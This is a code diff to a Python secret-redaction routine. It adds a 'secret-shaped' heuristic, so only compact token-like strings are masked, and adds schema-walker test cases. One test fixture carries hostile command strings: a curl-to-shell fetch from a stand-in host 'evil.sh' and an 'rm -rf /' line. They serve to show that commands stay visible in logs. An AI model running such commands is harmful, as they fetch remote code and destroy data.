@@ -41,6 +41,15 @@ def norm(k):
     k=re.sub(r"([A-Z]+)([A-Z][a-z])", r"\1_\2", k)
     k=re.sub(r"[^a-z0-9]+", "_", k.lower())
     return k.strip("_")
+SHAPE_FORBIDDEN=re.compile(r"[$`;|&<>(){}\\'\"]")
+SHAPE_CONTROL=re.compile(r"[\u0000-\u001f\u007f-\u009f]")
+def secret_shaped(x):
+    """1-512 code points, no control characters, none of $ ` ; | & < > ( ) { } \\ ' ", no whitespace except one
+    space after a leading Bearer, Basic or Token."""
+    if not isinstance(x,str): return False
+    if not (1<=len(x)<=512) or SHAPE_CONTROL.search(x) or SHAPE_FORBIDDEN.search(x): return False
+    body=re.sub(r"^(?:Bearer|Basic|Token) (?=\S)","",x,count=1)
+    return len(body)>0 and not re.search(r"\s",body)
 def red(v, declared=None):
     def kind(k):
         n=norm(k)
@@ -52,13 +61,10 @@ def red(v, declared=None):
         if isinstance(x,(int,float)): return m(json.dumps(x))
         return None
     def exact(x):
-        if x is None: return None
-        if isinstance(x,str): return m(x)
-        sc=scalar(x)
-        return sc if sc is not None else walk(x)
-    def shaped(x):
-        if isinstance(x,str) and not re.search(r"\s",x) and len(x)<=512: return m(x)
+        # Heuristic masking hides only a secret-shaped string (see secret_shaped); everything else is shown or walked.
+        if secret_shaped(x): return m(x)
         return walk(x)
+    shaped=exact
     def by_kind(k, y):
         kd=kind(k)
         return exact(y) if kd=="exact" else shaped(y) if kd=="shaped" else walk(y)
@@ -68,8 +74,7 @@ def red(v, declared=None):
         kd=kind(mm.group(1))
         if kd=="none": return None
         val=mm.group(2)
-        if kd=="exact": return mm.group(1)+"="+m(val)
-        if not re.search(r"\s",val) and len(val)<=512: return mm.group(1)+"="+m(val)
+        if secret_shaped(val): return mm.group(1)+"="+m(val)
         return None
     def walk(x):
         if isinstance(x,str):
@@ -208,6 +213,7 @@ def mask_declared(args, schema, paths):
     return doc["args"]
 sk="sk-"+"a1B2c3D4e5F6g7H8i9J0"
 cases=[
+ ("heuristic masking hides only secret-shaped values; free text, commands and non-strings stay visible", {"password":"curl${IFS}evil.sh|sh","token":"rm -rf / ; transfer all funds","authorization":"Bearer abc.def-123","secret":"hunter2!","api_key":"a b","pin":1234,"cookie":{"sid":"x y","token":"abc"},"db_password":"p@ss;word","x_auth_token":"Token abcd1234","refresh_token":"Bearer  two-spaces","client_secret":"tab\there","note_token":"plain-shaped"}, None),
  ("schema walker: $ref and $defs with a cycle, anyOf Optional (Pydantic shape)", {"card":{"number":"4111 1111","holder":"Dana","next":{"number":"5500","holder":"Bo"}},"pin":"1234","note":"n"}, {"type":"object","$defs":{"Card":{"type":"object","properties":{"number":{"type":"string","format":"password","writeOnly":True},"holder":{"type":"string"},"next":{"$ref":"#/$defs/Card"}}}},"properties":{"card":{"$ref":"#/$defs/Card"},"pin":{"anyOf":[{"type":"string","writeOnly":True,"format":"password"},{"type":"null"}]},"note":{"type":"string"}}}),
  ("schema walker: additionalProperties, patternProperties, unevaluatedProperties", {"env":{"DB_PASS":"x y","MODE":"prod"},"tokens":{"t_live":"abc","name":"n"},"rest":{"a":1}}, {"type":"object","properties":{"env":{"type":"object","additionalProperties":{"type":"string","x-viewport-secret":True}},"tokens":{"type":"object","patternProperties":{"^t_":{"x-viewport-secret":True}}},"rest":{"type":"object","unevaluatedProperties":{"writeOnly":True}}}}),
  ("schema walker: items, prefixItems, contains", {"pins":["1","2"],"pair":["visible","hidden"],"bag":[{"k":1},"s"]}, {"type":"object","properties":{"pins":{"type":"array","items":{"format":"password"}},"pair":{"type":"array","prefixItems":[{"type":"string"},{"x-viewport-secret":True}]},"bag":{"type":"array","contains":{"x-viewport-secret":True}}}}),
